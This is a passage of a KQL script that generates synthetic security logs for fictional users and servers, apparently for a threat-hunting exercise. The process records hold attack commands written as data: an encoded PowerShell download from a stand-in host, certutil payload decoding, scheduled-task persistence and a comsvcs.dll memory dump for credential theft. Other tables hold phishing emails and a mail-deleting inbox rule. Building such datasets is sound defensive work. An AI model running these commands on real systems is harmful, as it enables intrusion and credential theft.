(Seed % 100) * 1m\n        | where dayofweek(TimeGenerated) !in (0d, 6d)\n        | project TimeGenerated, UserId = Upn, Operation = iff(Seed % 3 == 0, \"FileDownloaded\", \"FileAccessed\"), OfficeWorkload = \"SharePoint\", ClientIP = iff(Seed % 5 < 3, \"192.0.2.10\", Home), SourceFileName = strcat(tostring(dynamic([\"Plan\",\"Budget\",\"Notes\",\"Forecast\",\"Contract\"])[toint(Seed % 5)]), \"-\", Seed, \".docx\"), Site = Department, Parameters = \"\"),\n    (range F from 1 to 412 step 1\n        | project TimeGenerated = T0 - 46.8h + F * 4s, UserId = \"maya.chen@example.com\", Operation = \"FileDownloaded\", OfficeWorkload = \"SharePoint\", ClientIP = \"203.0.113.77\", SourceFileName = case(F == 1, \"Payroll-2026.xlsx\", F % 3 == 0, strcat(\"Payslips-\", F, \".pdf\"), strcat(\"Supplier-\", F, \".xlsx\")), Site = \"Finance\", Parameters = \"\"),\n    (range F from 1 to 160 step 1\n        | project TimeGenerated = T0 - 262h + F * 9s, UserId = \"omar.haddad@example.com\", Operation = \"FileDownloaded\", OfficeWorkload = \"SharePoint\", ClientIP = \"198.18.203.12\", SourceFileName = strcat(\"Dataset-\", F, \".csv\"), Site = \"Engineering\", Parameters = \"\"),\n    (datatable(Hours:real, Alias:string, Operation:string, Ip:string, Parameters:string)[\n        130.4, \"maya.chen\", \"New-InboxRule\", \"203.0.113.77\", \"[{\\\"Name\\\":\\\"Name\\\",\\\"Value\\\":\\\".\\\"},{\\\"Name\\\":\\\"SubjectOrBodyContainsWords\\\",\\\"Value\\\":\\\"payroll;invoice;security alert\\\"},{\\\"Name\\\":\\\"DeleteMessage\\\",\\\"Value\\\":\\\"True\\\"}]\",\n        330.0, \"hugo.dubois\", \"New-InboxRule\", \"198.18.7.17\", \"[{\\\"Name\\\":\\\"Name\\\",\\\"Value\\\":\\\"Newsletters\\\"},{\\\"Name\\\":\\\"MoveToFolder\\\",\\\"Value\\\":\\\"News\\\"}]\",\n        505.0, \"liam.walsh\", \"New-InboxRule\", \"198.18.204.12\", \"[{\\\"Name\\\":\\\"Name\\\",\\\"Value\\\":\\\"Travel\\\"},{\\\"Name\\\":\\\"MoveToFolder\\\",\\\"Value\\\":\\\"Trips\\\"}]\"\n        ]\n        | project TimeGenerated = T0 - Hours * 1h, UserId = strcat(Alias, \"@example.com\"), Operation, OfficeWorkload = \"Exchange\", ClientIP = Ip, SourceFileName = \"\", Site = \"\", Parameters)\n    | where TimeGenerated < T0\n    | project TimeGenerated, UserId, Operation, OfficeWorkload, ClientIP, OfficeObjectId = iff(isempty(SourceFileName), Operation, strcat(\"https://example.sharepoint.com/sites/\", Site, \"/Shared Documents/\", SourceFileName)), SourceFileName, Parameters, ResultStatus = \"Succeeded\");\nlet SampleDevices = materialize(\n    union\n    (SamplePeople | project DeviceName = tolower(Laptop), Person = Alias, Group = \"Workstations\", Os = case(N % 9 == 4 and N < 120, \"macOS\", N % 10 == 3 and N < 120, \"Windows10\", \"Windows11\"), Type = \"Workstation\", N),\n    (range N from 0 to 39 step 1 | project DeviceName = strcat(\"srv-\", 100 + N), Person = \"svc-monitor\", Group = \"Servers\", Os = iff(N % 6 == 5, \"Linux\", iff(N % 4 == 0, \"WindowsServer2019\", \"WindowsServer2022\")), Type = \"Server\", N = 300 + N),\n    (datatable(DeviceName:string, Person:string, Group:string, Os:string, Type:string, N:long)[\n        \"fin-sql-02\", \"svc-sql\", \"Servers\", \"WindowsServer2019\", \"Server\", 400,\n        \"bkp-01\", \"svc-backup\", \"Servers\", \"WindowsServer2022\", \"Server\", 401,\n        \"scan-01\", \"svc-scan\", \"Servers\", \"Linux\", \"Server\", 402,\n        \"dc-01\", \"svc-monitor\", \"Domain controllers\", \"WindowsServer2022\", \"Server\", 403,\n        \"dc-02\", \"svc-monitor\", \"Domain controllers\", \"WindowsServer2022\", \"Server\", 404])\n    | extend DeviceId = substring(hash_sha1(DeviceName), 0, 40));\nlet DeviceInfo = materialize(\n    union\n    (SampleDevices\n        | mv-expand Day = range(0, 13) to typeof(int)\n        | extend Silent = (N in (17, 58) and Day < 9) or (N == 312 and Day < 3)\n        | extend Health = case(Silent, \"Inactive\", N in (33, 71), \"ImpairedCommunication\", N == 321, \"NoSensorData\", \"Active\")\n        | extend Old = N % 23 == 6\n        | project TimeGenerated = T0 - Day * 1d - (N % 60) * 1m, DeviceId, DeviceName, DeviceType = Type, DeviceCategory = \"Endpoint\", OSPlatform = Os, OSVersionInfo = iff(Os startswith \"Windows1\", \"25H2\", \"\"), ClientVersion = iff(Old, \"10.8735.26100.5074\", \"10.8840.26200.7462\"), OnboardingStatus = \"Onboarded\", SensorHealthState = Health, ExposureLevel = case(N % 17 == 2, \"High\", N % 5 == 1, \"Medium\", \"Low\"), IsInternetFacing = N in (304, 319), PublicIP = \"192.0.2.10\", MachineGroup = Group, LoggedOnUsers = tostring(pack_array(bag_pack(\"UserName\", Person)))),\n    (range N from 1 to 9 step 1\n        | project TimeGenerated = T0 - N * 1h, DeviceId = hash_sha1(strcat(\"new\", N)), DeviceName = case(N <= 4, strcat(\"desktop-\", 7000 + N * 37), N <= 7, strcat(\"lab-vm-\", N), strcat(\"print-\", N)), DeviceType = case(N <= 4, \"Workstation\", N <= 7, \"Server\", \"Printer\"), DeviceCategory = iff(N <= 7, \"Endpoint\", \"IoT\"), OSPlatform = case(N <= 4, \"Windows10\", N <= 7, \"Linux\", \"\"), OSVersionInfo = \"\", ClientVersion = \"\", OnboardingStatus = iff(N <= 7, \"Can be onboarded\", \"Unsupported\"), SensorHealthState = \"\", ExposureLevel = \"\", IsInternetFacing = false, PublicIP = \"\", MachineGroup = \"\", LoggedOnUsers = \"\")\n    | extend LoggedOnUsers = todynamic(LoggedOnUsers));\nlet SampleStart = T0 - 20.9h;\nlet DeviceProcessEvents = materialize(\n    union\n    (SampleDevices\n        | where Os startswith \"Windows\"\n        | mv-expand Day = range(0, iff(DeviceName == \"fin-sql-02\", 39, 13)) to typeof(int)\n        | mv-expand Kind = range(0, 5) to typeof(int)\n        | where hash(strcat(DeviceName, Day, Kind, \"run\"), 100) < iff(Type == \"Server\", 45, 70)\n        | extend Row = iff(Type == \"Server\", 6 + Kind, Kind)\n        | extend Spec = dynamic([\n            [\"msedge.exe\",\"C:\\\\Program Files (x86)\\\\Microsoft\\\\Edge\\\\Application\\\\msedge.exe\",\"\\\"msedge.exe\\\" --profile-directory=Default\",\"explorer.exe\",\"Microsoft Corporation\"],\n            [\"EXCEL.EXE\",\"C:\\\\Program Files\\\\Microsoft Office\\\\root\\\\Office16\\\\EXCEL.EXE\",\"\\\"EXCEL.EXE\\\" /dde\",\"explorer.exe\",\"Microsoft Corporation\"],\n            [\"OUTLOOK.EXE\",\"C:\\\\Program Files\\\\Microsoft Office\\\\root\\\\Office16\\\\OUTLOOK.EXE\",\"\\\"OUTLOOK.EXE\\\"\",\"explorer.exe\",\"Microsoft Corporation\"],\n            [\"ms-teams.exe\",\"C:\\\\Program Files\\\\WindowsApps\\\\MSTeams\\\\ms-teams.exe\",\"\\\"ms-teams.exe\\\"\",\"explorer.exe\",\"Microsoft Corporation\"],\n            [\"powershell.exe\",\"C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe\",\"powershell.exe -File C:\\\\IT\\\\inventory.ps1\",\"svchost.exe\",\"Microsoft Corporation\"],\n            [\"svchost.exe\",\"C:\\\\Windows\\\\System32\\\\svchost.exe\",\"svchost.exe -k netsvcs\",\"services.exe\",\"Microsoft Corporation\"],\n            [\"sqlservr.exe\",\"C:\\\\Program Files\\\\Microsoft SQL Server\\\\Binn\\\\sqlservr.exe\",\"\\\"sqlservr.exe\\\" -sMSSQLSERVER\",\"services.exe\",\"Microsoft Corporation\"],\n            [\"healthagent.exe\",\"C:\\\\Program Files\\\\Contoso Health\\\\healthagent.exe\",\"healthagent.exe --interval 60\",\"services.exe\",\"Contoso Health\"],\n            [\"svchost.exe\",\"C:\\\\Windows\\\\System32\\\\svchost.exe\",\"svchost.exe -k netsvcs\",\"services.exe\",\"Microsoft Corporation\"],\n            [\"powershell.exe\",\"C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe\",\"powershell.exe -File C:\\\\IT\\\\patch.ps1\",\"svchost.exe\",\"Microsoft Corporation\"],\n            [\"w3wp.exe\",\"C:\\\\Windows\\\\System32\\\\inetsrv\\\\w3wp.exe\",\"w3wp.exe -ap DefaultAppPool\",\"svchost.exe\",\"Microsoft Corporation\"],\n            [\"cmd.exe\",\"C:\\\\Windows\\\\System32\\\\cmd.exe\",\"cmd.exe /c C:\\\\IT\\\\rotate-logs.cmd\",\"svchost.exe\",\"Microsoft Corporation\"]])[Row]\n        | extend TimeGenerated = T0 - Day * 1d - (hash(strcat(DeviceName, Day, Kind), 1300)) * 1m\n        | project TimeGenerated, DeviceName, FileName = tostring(Spec[0]), FolderPath = tostring(Spec[1]), ProcessCommandLine = tostring(Spec[2]), ProcessId = tolong(4000 + hash(strcat(DeviceName, Day, Kind, \"pid\"), 9000)), AccountName = iff(Type == \"Server\", \"system\", Person), InitiatingProcessFileName = tostring(Spec[3]), InitiatingProcessCommandLine = tostring(Spec[3]), InitiatingProcessId = tolong(700 + Row), InitiatingProcessParentFileName = \"wininit.exe\", InitiatingProcessParentId = tolong(500), ProcessVersionInfoCompanyName = tostring(Spec[4])),\n    (datatable(Minute:real, DeviceName:string, FileName:string, FolderPath:string, ProcessCommandLine:string, ProcessId:long, AccountName:string, InitiatingProcessFileName:string, InitiatingProcessId:long, InitiatingProcessParentFileName:string, InitiatingProcessParentId:long, Company:string)[\n        0.0, \"fin-sql-02\", \"WmiPrvSE.exe\", \"C:\\\\Windows\\\\System32\\\\wbem\\\\WmiPrvSE.exe\", \"WmiPrvSE.exe -secured -Embedding\", 6120, \"network service\", \"svchost.exe\", 912, \"services.exe\", 640, \"Microsoft Corporation\",\n        0.2, \"fin-sql-02\", \"cmd.exe\", \"C:\\\\Windows\\\\System32\\\\cmd.exe\", \"cmd.exe /Q /c whoami /groups\", 6312, \"maya.chen\", \"WmiPrvSE.exe\", 6120, \"svchost.exe\", 912, \"Microsoft Corporation\",\n        0.3, \"fin-sql-02\", \"whoami.exe\", \"C:\\\\Windows\\\\System32\\\\whoami.exe\", \"whoami /groups\", 6340, \"maya.chen\", \"cmd.exe\", 6312, \"WmiPrvSE.exe\", 6120, \"Microsoft Corporation\",\n        1.4, \"fin-sql-02\", \"net.exe\", \"C:\\\\Windows\\\\System32\\\\net.exe\", \"net group \\\"Domain Admins\\\" /domain\", 6402, \"maya.chen\", \"cmd.exe\", 6312, \"WmiPrvSE.exe\", 6120, \"Microsoft Corporation\",\n        2.1, \"fin-sql-02\", \"nltest.exe\", \"C:\\\\Windows\\\\System32\\\\nltest.exe\", \"nltest /domain_trusts\", 6417, \"maya.chen\", \"cmd.exe\", 6312, \"WmiPrvSE.exe\", 6120, \"Microsoft Corporation\",\n        4.0, \"fin-sql-02\", \"powershell.exe\", \"C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe\", \"powershell.exe -nop -w hidden -enc SQBuAHYAbwBrAGUALQBXAGUAYgBSAGUAcQB1AGUAcwB0ACAAaAB0AHQAcABzADoALwAvAGMAZABuAC4AZQB4AGEAbQBwAGwAZQAuAG4AZQB0AC8AdQAuAGQAYQB0ACAALQBPAHUAdABGAGkAbABlACAAQwA6AFwAUAByAG8AZwByAGEAbQBEAGEAdABhAFwAdQAuAGQAYQB0AA==\", 6533, \"maya.chen\", \"cmd.exe\", 6312, \"WmiPrvSE.exe\", 6120, \"Microsoft Corporation\",\n        4.6, \"fin-sql-02\", \"certutil.exe\", \"C:\\\\Windows\\\\System32\\\\certutil.exe\", \"certutil -decode C:\\\\ProgramData\\\\u.dat C:\\\\ProgramData\\\\updater.exe\", 6610, \"maya.chen\", \"powershell.exe\", 6533, \"cmd.exe\", 6312, \"Microsoft Corporation\",\n        5.0, \"fin-sql-02\", \"updater.exe\", \"C:\\\\ProgramData\\\\updater.exe\", \"C:\\\\ProgramData\\\\updater.exe -s\", 6688, \"maya.chen\", \"powershell.exe\", 6533, \"cmd.exe\", 6312, \"\",\n        6.3, \"fin-sql-02\", \"schtasks.exe\", \"C:\\\\Windows\\\\System32\\\\schtasks.exe\", \"schtasks /create /tn \\\"Edge Update Check\\\" /tr C:\\\\ProgramData\\\\updater.exe /sc minute /mo 5 /ru SYSTEM\", 6721, \"maya.chen\", \"updater.exe\", 6688, \"powershell.exe\", 6533, \"Microsoft Corporation\",\n        7.8, \"fin-sql-02\", \"rundll32.exe\", \"C:\\\\Windows\\\\System32\\\\rundll32.exe\", \"rundll32.exe C:\\\\Windows\\\\System32\\\\comsvcs.dll, MiniDump 712 C:\\\\ProgramData\\\\d.bin full\", 6790, \"system\", \"updater.exe\", 6688, \"powershell.exe\", 6533, \"Microsoft Corporation\",\n        -2466.0, \"hr-lt-203\", \"msedge.exe\", \"C:\\\\Program Files (x86)\\\\Microsoft\\\\Edge\\\\Application\\\\msedge.exe\", \"\\\"msedge.exe\\\" https://login.example.net/verify\", 8110, \"priya.nair\", \"OUTLOOK.EXE\", 7712, \"explorer.exe\", 4210, \"Microsoft Corporation\",\n        -2455.0, \"hr-lt-203\", \"wscript.exe\", \"C:\\\\Windows\\\\System32\\\\wscript.exe\", \"wscript.exe C:\\\\Users\\\\priya.nair\\\\Downloads\\\\Invoice_4471.js\", 8240, \"priya.nair\", \"msedge.exe\", 8110, \"OUTLOOK.EXE\", 7712, \"Microsoft Corporation\"]\n        | project TimeGenerated = SampleStart + Minute * 1m, DeviceName, FileName, FolderPath, ProcessCommandLine, ProcessId, AccountName, InitiatingProcessFileName, InitiatingProcessCommandLine = InitiatingProcessFileName, InitiatingProcessId, InitiatingProcessParentFileName, InitiatingProcessParentId, ProcessVersionInfoCompanyName = Company),\n    (range Hit from 0 to 5 step 1\n        | project TimeGenerated = T0 - Hit * 2d - 3h, DeviceName = \"eng-lt-118\", FileName = \"bitsadmin.exe\", FolderPath = \"C:\\\\Windows\\\\System32\\\\bitsadmin.exe\", ProcessCommandLine = \"bitsadmin /transfer build https://builds.example.com/agent.zip C:\\\\build\\\\agent.zip\", ProcessId = tolong(9100 + Hit), AccountName = \"omar.haddad\", InitiatingProcessFileName = \"cmd.exe\", InitiatingProcessCommandLine = \"cmd.exe /c build.cmd\", InitiatingProcessId = tolong(9000), InitiatingProcessParentFileName = \"explorer.exe\", InitiatingProcessParentId = tolong(4100), ProcessVersionInfoCompanyName = \"Microsoft Corporation\")\n    | extend DeviceId = substring(hash_sha1(DeviceName), 0, 40), AccountUpn = iff(AccountName has \".\", strcat(AccountName, \"@example.com\"), \"\"), SHA256 = hash_sha256(tolower(FolderPath)), ProcessCreationTime = TimeGenerated, InitiatingProcessCreationTime = TimeGenerated - 5m);\nlet DeviceNetworkEvents = materialize(\n    union\n    (SampleDevices\n        | mv-expand Day = range(0, iff(DeviceName == \"fin-sql-02\", 39, 13)) to typeof(int)\n        | mv-expand Kind = range(0, 3) to typeof(int)\n        | extend Site = dynamic([[\"teams.microsoft.com\",\"192.0.2.101\"],[\"outlook.office365.com\",\"192.0.2.102\"],[\"news.example.org\",\"192.0.2.140\"],[\"cdn.example.com\",\"192.0.2.150\"]])[Kind]\n        | project TimeGenerated = T0 - Day * 1d - (hash(strcat(DeviceName, Day, Kind, \"net\"), 1300)) * 1m, DeviceName, RemoteIP = tostring(Site[1]), RemotePort = 443, RemoteUrl = tostring(Site[0]), InitiatingProcessFileName = iff(Type == \"Server\", \"svchost.exe\", \"msedge.exe\"), InitiatingProcessAccountName = Person, Company = \"Microsoft Corporation\"),\n    (range Beat from 0 to 250 step 1\n        | project TimeGenerated = SampleStart + 5m + Beat * 5m + (hash(Beat, 21) - 10) * 1s, DeviceName = \"fin-sql-02\", RemoteIP = \"198.51.100.23\", RemotePort = 443, RemoteUrl = \"cdn.example.net\", InitiatingProcessFileName = \"updater.exe\", InitiatingProcessAccountName = \"system\", Company = \"\"),\n    (SampleDevices\n        | where Type == \"Server\"\n        | mv-expand Beat = range(0, iff(DeviceName == \"fin-sql-02\", 960, 71)) to typeof(int)\n        | project TimeGenerated = T0 - Beat * 1h - N * 1s, DeviceName, RemoteIP = \"10.20.0.60\", RemotePort = 8443, RemoteUrl = \"health.example.com\", InitiatingProcessFileName = \"healthagent.exe\", InitiatingProcessAccountName = \"system\", Company = \"Contoso Health\"),\n    (range Beat from 0 to 90 step 1\n        | project TimeGenerated = T0 - Beat * 30m + (hash(strcat(\"sync\", Beat), 200)) * 1s, DeviceName = \"eng-lt-118\", RemoteIP = \"192.0.2.77\", RemotePort = 443, RemoteUrl = \"sync.example.org\", InitiatingProcessFileName = \"notesync.exe\", InitiatingProcessAccountName = \"omar.haddad\", Company = \"Notes Ltd\")\n    | where TimeGenerated < T0\n    | project TimeGenerated, DeviceId = substring(hash_sha1(DeviceName), 0, 40), DeviceName, ActionType = \"ConnectionSuccess\", RemoteIP, RemotePort = toint(RemotePort), RemoteUrl, RemoteIPType = iff(RemoteIP startswith \"10.\", \"Private\", \"Public\"), LocalPort = toint(50000), Protocol = \"Tcp\", InitiatingProcessFileName, InitiatingProcessCommandLine = InitiatingProcessFileName, InitiatingProcessId = tolong(iff(InitiatingProcessFileName == \"updater.exe\", 6688, 4000)), InitiatingProcessAccountName, InitiatingProcessAccountUpn = iff(InitiatingProcessAccountName has \".\", strcat(InitiatingProcessAccountName, \"@example.com\"), \"\"), InitiatingProcessVersionInfoCompanyName = Company);\nlet DeviceFileEvents = materialize(\n    datatable(Minute:real, DeviceName:string, FileName:string, FolderPath:string, Origin:string, By:string, ByPid:long, Who:string)[\n        4.3, \"fin-sql-02\", \"u.dat\", \"C:\\\\ProgramData\\\\u.dat\", \"https://cdn.example.net/u.dat\", \"powershell.exe\", 6533, \"maya.chen\",\n        4.7, \"fin-sql-02\", \"updater.exe\", \"C:\\\\ProgramData\\\\updater.exe\", \"\", \"certutil.exe\", 6610, \"maya.chen\",\n        7.9, \"fin-sql-02\", \"d.bin\", \"C:\\\\ProgramData\\\\d.bin\", \"\", \"rundll32.exe\", 6790, \"system\",\n        610.0, \"fin-sql-02\", \"hr.7z\", \"C:\\\\ProgramData\\\\hr.7z\", \"\", \"7z.exe\", 6990, \"system\",\n        -2456.0, \"hr-lt-203\", \"Invoice_4471.js\", \"C:\\\\Users\\\\priya.nair\\\\Downloads\\\\Invoice_4471.js\", \"https://login.example.net/verify/Invoice_4471.js\", \"msedge.exe\", 8110, \"priya.nair\"]\n    | project TimeGenerated = SampleStart + Minute * 1m, DeviceId = substring(hash_sha1(DeviceName), 0, 40), DeviceName, ActionType = \"FileCreated\", FileName, FolderPath, SHA256 = hash_sha256(tolower(FolderPath)), FileOriginUrl = Origin, FileSize = tolong(184320), InitiatingProcessFileName = By, InitiatingProcessId = ByPid, InitiatingProcessAccountName = Who, InitiatingProcessAccountUpn = iff(Who has \".\", strcat(Who, \"@example.com\"), \"\"));\nlet DeviceLogonEvents = materialize(\n    union\n    (SampleDevices\n        | where Type == \"Workstation\"\n        | mv-expand Day = range(0, 13) to typeof(int)\n        | project TimeGenerated = startofday(T0) - Day * 1d + 8h + (N % 60) * 1m, DeviceName, AccountName = Person, LogonType = \"Interactive\", IsLocalAdmin = N % 19 == 3, RemoteIP = \"\", ActionType = \"LogonSuccess\", FailureReason = \"\"),\n    (SampleDevices\n        | where Type == \"Server\" and DeviceName !in (\"dc-01\", \"dc-02\")\n        | mv-expand Who = dynamic([\"svc-monitor\", \"svc-backup\"]) to typeof(string)\n        | mv-expand Day = range(0, 13) to typeof(int)\n        | project TimeGenerated = startofday(T0) - Day * 1d + 2h + (N % 60) * 1m, DeviceName, AccountName = Who, LogonType = \"Network\", IsLocalAdmin = true, RemoteIP = \"10.20.0.60\", ActionType = \"LogonSuccess\", FailureReason = \"\"),\n    (datatable(DeviceName:string, AccountName:string, LogonType:string, IsLocalAdmin:bool, Every:int)[\n        \"fin-sql-02\", \"maya.chen\", \"Network\", false, 2,\n        \"fin-sql-02\", \"tom.reyes\", \"RemoteInteractive\", true, 3,\n        \"srv-104\", \"tom.reyes\", \"RemoteInteractive\", true, 4,\n        \"srv-110\", \"omar.haddad\", \"RemoteInteractive\", true, 1,\n        \"srv-110\", \"svc-deploy\", \"Service\", true, 1,\n        \"srv-122\", \"svc-deploy\", \"Network\", true, 1,\n        \"it-lt-007\", \"tom.reyes\", \"Interactive\", true, 1,\n        \"dc-01\", \"tom.reyes\", \"RemoteInteractive\", true, 5,\n        \"dc-01\", \"svc-backup\", \"Network\", true, 1,\n        \"dc-02\", \"svc-backup\", \"Network\", true, 1]\n        | mv-expand Day = range(0, 13) to typeof(int)\n        | where Day % Every == 0\n        | project TimeGenerated = startofday(T0) - Day * 1d + 10h + (hash(strcat(DeviceName, AccountName, Day), 200)) * 1m, DeviceName, AccountName, LogonType, IsLocalAdmin, RemoteIP = \"198.18.202.12\", ActionType = \"LogonSuccess\", FailureReason = \"\"),\n    (range Try from 1 to 640 step 1\n        | project TimeGenerated = T0 - 30h + Try * 70s, DeviceName = \"srv-104\", AccountName = tostring(dynamic([\"administrator\",\"admin\",\"test\",\"backup\",\"sql\"])[toint(Try % 5)]), LogonType = \"RemoteInteractive\", IsLocalAdmin = false, RemoteIP = strcat(\"203.0.113.\", 120 + Try % 6), ActionType = \"LogonFailed\", FailureReason = \"InvalidUserNameOrPassword\"),\n    (SampleDevices\n        | where Type == \"Server\"\n        | extend TimeGenerated = T0 - 50h + N * 3s\n        | project TimeGenerated, DeviceName, AccountName = \"svc-scan\", LogonType = \"Network\", IsLocalAdmin = false, RemoteIP = \"10.20.0.50\", ActionType = \"LogonFailed\", FailureReason = \"InvalidUserNameOrPassword\"),\n    (print TimeGenerated = T0 - 20.9h, DeviceName = \"fin-sql-02\", AccountName = \"maya.chen\", LogonType = \"Network\", IsLocalAdmin = true, RemoteIP = \"10.80.4.19\", ActionType = \"LogonSuccess\", FailureReason = \"\")\n    | where TimeGenerated < T0\n    | project TimeGenerated, DeviceId = substring(hash_sha1(DeviceName), 0, 40), DeviceName, ActionType, AccountName, AccountDomain = \"example\", LogonType, IsLocalAdmin, RemoteIP, RemoteIPType = case(RemoteIP == \"\", \"\", RemoteIP startswith \"10.\", \"Private\", \"Public\"), RemoteDeviceName = \"\", FailureReason, Protocol = \"Negotiate\");\nlet EmailEvents = materialize(\n    union\n    (SamplePeople\n        | mv-expand Day = range(0, 13) to typeof(int)\n        | mv-expand Slot = range(0, 4) to typeof(int)\n        | extend Seed = hash(strcat(\"mail\", Alias, Day, Slot), 1000)\n        | extend Vendor = tostring(dynamic([\"printworks.example\",\"northlaw.example\",\"railbooking.example\",\"harbourbank.example\",\"dailybrief.example\"])[toint(Seed % 5)])\n        | extend Spam = Slot < 4 and Seed % 31 == 4, Out = Slot == 4\n        | project TimeGenerated = startofday(T0) - Day * 1d + 7h + Slot * 2h + (Seed % 110) * 1m, Id = strcat(\"m-\", Alias, \"-\", Day, \"-\", Slot), Subject = iff(Spam, \"You have won a prize\", tostring(dynamic([\"Order update\",\"Minutes of the meeting\",\"Invoice 2291\",\"Your booking\",\"Weekly news\"])[toint(Seed % 5)])), From = iff(Out, Upn, strcat(\"office\", Seed % 9, \"@\", Vendor)), Show = iff(Out, Alias, strcat(\"Office \", Seed % 9)), To = iff(Out, strcat(\"office\", Seed % 9, \"@\", Vendor), Upn), Direction = iff(Out, \"Outbound\", \"Inbound\"), Action = iff(Spam, \"Junked\", \"Delivered\"), Place = iff(Spam, \"Junk folder\", iff(Out, \"External\", \"Inbox/folder\")), Threat = iff(Spam, \"Spam\", \"\"), Detect = iff(Spam, \"{\\\"Spam\\\":[\\\"Advanced filter\\\"]}\", \"\"), OrgAction = \"\", OrgPolicy = \"\", Rule = \"\", Auth = \"pass\", Sender = \"192.0.2.180\", First = iff(Seed % 43 == 1, 1, 0), Links = 1, Files = 0, Policy = \"\"),\n    (SamplePeople\n        | where N % 4 == 2 or Alias in (\"priya.nair\", \"hana.sato\", \"liam.walsh\", \"omar.haddad\")\n        | extend Seed = hash(strcat(\"phish\", Alias), 100)\n        | extend Late = Alias in (\"priya.nair\", \"hana.sato\", \"liam.walsh\", \"omar.haddad\") or Seed < 62\n        | project TimeGenerated = T0 - 62.6h + N * 4s, Id = strcat(\"phish-\", Alias), Subject = \"Verify your mailbox before it is closed\", From = \"service.desk@examp1e.com\", Show = \"IT Service Desk\", To = Upn, Direction = \"Inbound\", Action = iff(Late, \"Delivered\", \"Blocked\"), Place = iff(Late, \"Inbox/folder\", \"Quarantine\"), Threat = iff(Late, \"\", \"Phish\"), Detect = iff(Late, \"\", \"{\\\"Phish\\\":[\\\"URL detonation reputation\\\"]}\"), OrgAction = \"\", OrgPolicy = \"\", Rule = \"\", Auth = \"pass\", Sender = \"198.51.100.66\", First = 1, Links = 1, Files = 0, Policy = iff(Late, \"\", \"Antispam phishing\")),\n    (SamplePeople\n        | where N % 13 == 5\n        | project TimeGenerated = T0 - 118h + N * 3s, Id = strcat(\"remit-\", Alias), Subject = \"Remittance advice 88213\", From = \"accounts@supplier.example\", Show = \"Supplier accounts\", To = Upn, Direction = \"Inbound\", Action = \"Delivered\", Place = \"Inbox/folder\", Threat = \"Phish\", Detect = \"{\\\"Phish\\\":[\\\"File detonation reputation\\\"]}\", OrgAction = \"Allow\", OrgPolicy = \"Tenant Allow/Block List\", Rule = \"\", Auth = \"pass\", Sender = \"198.51.100.90\", First = 0, Links = 0, Files = 1, Policy = \"\"),\n    (SamplePeople\n        | where Department == \"Finance\" and N % 2 == 0\n        | project TimeGenerated = T0 - 33h + N * 11s, Id = strcat(\"favour-\", Alias), Subject = \"Quick favour\", From = \"hugo.dubois.office@freemail.example\", Show = \"Hugo Dubois\", To = Upn, Direction = \"Inbound\", Action = \"Delivered\", Place = \"Inbox/folder\", Threat = \"\", Detect = \"\", OrgAction = \"\", OrgPolicy = \"\", Rule = \"\", Auth = \"pass\", Sender = \"198.51.100.91\", First = 1, Links = 0, Files = 0, Policy = \"\"),\n    (range N from 1 to 900 step 1\n        | extend Person = SamplePerson(N % 120), Tool = toint(N % 3)\n        | project TimeGenerated = T0 - (N * 22) * 1m, Id = strcat(\"self-\", N), Subject = tostring(dynamic([\"Your payslip is ready\",\"Company news\",\"Ticket update\"])[Tool]), From = tostring(dynamic([\"payroll@example.com\",\"news@example.com\",\"help@example.com\"])[Tool]), Show = tostring(dynamic([\"Payroll\",\"Company news\",\"Help desk\"])[Tool]), To = strcat(Person, \"@example.com\"), Direction = \"Inbound\", Action = \"Delivered\", Place = iff(Tool == 1 and N % 4 == 0, \"Junk folder\", \"Inbox/folder\"), Threat = \"\", Detect = \"\", OrgAction = \"\", OrgPolicy = \"\", Rule = iff(Tool == 1, \"Company news skips filtering\", \"\"), Auth = tostring(dynamic([\"pass\",\"fail\",\"pass\"])[Tool]), Sender = tostring(dynamic([\"192.0.2.201\",\"192.0.2.202\",\"192.0.2.203\"])[Tool]), First = 0, Links = 1, Files = 0, Policy = \"\"),\n    (range N from 1 to 5 step 1\n        | project TimeGenerated = T0 - 52h + N * 7m, Id = strcat(\"benefit-\", N), Subject = \"Benefits enrolment 2027\", From = \"hr@example-benefits.test\", Show = \"Benefits team\", To = strcat(SamplePerson(N * 11), \"@example.com\"), Direction = \"Inbound\", Action = \"Blocked\", Place = \"Quarantine\", Threat = \"Phish\", Detect = \"{\\\"Phish\\\":[\\\"Impersonation domain\\\"]}\", OrgAction = \"\", OrgPolicy = \"\", Rule = \"\", Auth = \"fail\", Sender = \"198.51.100.64\", First = 0, Links = 0, Files = 0, Policy = \"Anti-phishing spoof\"),\n    (range N from 1 to 14 step 1\n        | project TimeGenerated = T0 - 160h + N * 2h, Id = strcat(\"spoof-\", N), Subject = \"Updated bank details\", From = \"finance@example.com\", Show = \"Finance\", To = strcat(SamplePerson(N * 7), \"@example.com\"), Direction = \"Inbound\", Action = \"Blocked\", Place = \"Quarantine\", Threat = \"Phish\", Detect = \"{\\\"Phish\\\":[\\\"Spoof DMARC\\\"]}\", OrgAction = \"\", OrgPolicy = \"\", Rule = \"\", Auth = \"fail\", Sender = \"198.51.100.77\", First = 0, Links = 0, Files = 0, Policy = \"Anti-phishing spoof\")\n    | where TimeGenerated < T0\n    | project TimeGenerated, NetworkMessageId = Id, Subject, SenderFromAddress = From, SenderFromDomain = tostring(split(From, \"@\")[1]), SenderDisplayName = Show, SenderMailFromDomain = iff(Sender == \"192.0.2.202\", \"bounce.mailer.example\", tostring(split(From, \"@\")[1])), SenderIPv4 = Sender, RecipientEmailAddress = To, RecipientDomain = tostring(split(To, \"@\")[1]), EmailDirection = Direction, DeliveryAction = Action, DeliveryLocation = Place, LatestDeliveryLocation = \"\", LatestDeliveryAction = \"\", ThreatTypes = Threat, ThreatNames = \"\", DetectionMethods = Detect, ConfidenceLevel = \"\", EmailAction = iff(Action == \"Blocked\", \"Send to quarantine\", \"\"), EmailActionPolicy = Policy, OrgLevelAction = OrgAction, OrgLevelPolicy = OrgPolicy, UserLevelAction = \"\", UserLevelPolicy = \"\", ExchangeTransportRule = Rule, Connectors = \"\", AuthenticationDetails = strcat(\"{\\\"SPF\\\":\\\"\", iff(Sender == \"192.0.2.202\", \"pass\", Auth), \"\\\",\\\"DKIM\\\":\\\"\", iff(Auth == \"pass\", \"pass\", \"none\"), \"\\\",\\\"DMARC\\\":\\\"\", Auth, \"\\\",\\\"CompAuth\\\":\\\"\", iff(Sender == \"192.0.2.202\", \"pass\", Auth), \"\\\"}\"), IsFirstContact = toint(First), UrlCount = toint(Links), 